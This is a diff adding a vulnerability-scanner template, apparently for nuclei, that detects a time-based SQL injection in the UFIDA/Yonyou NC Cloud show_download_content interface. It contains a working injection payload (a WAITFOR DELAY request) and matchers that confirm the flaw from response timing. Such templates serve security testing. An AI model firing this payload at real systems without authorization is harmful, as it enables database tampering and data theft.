@@ -1,0 +1,33 @@
+id: yonyou-ufida-cloud-sqli
+name: UFIDA NC Cloud - SQL Injection
+author: s4e-io
+severity: high
+description: The NC-Cloud system's show_download_content interface has a SQL injection vulnerability, which allows attackers to manipulate the database through maliciously constructed SQL statements, resulting in data leaks, tampering or destruction, and seriously threatening system security.
+tags:
+- time-based-sqli
+- sqli
+- yonyou
+- ufida
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/xc_214/article/details/141884644
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /ebvp/infopub/show_download_content;.js?id=1'';WAITFOR+DELAY+''0:0:6''-- HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=6
+    - status_code == 500
+    - contains(tolower(body), "yonyou")
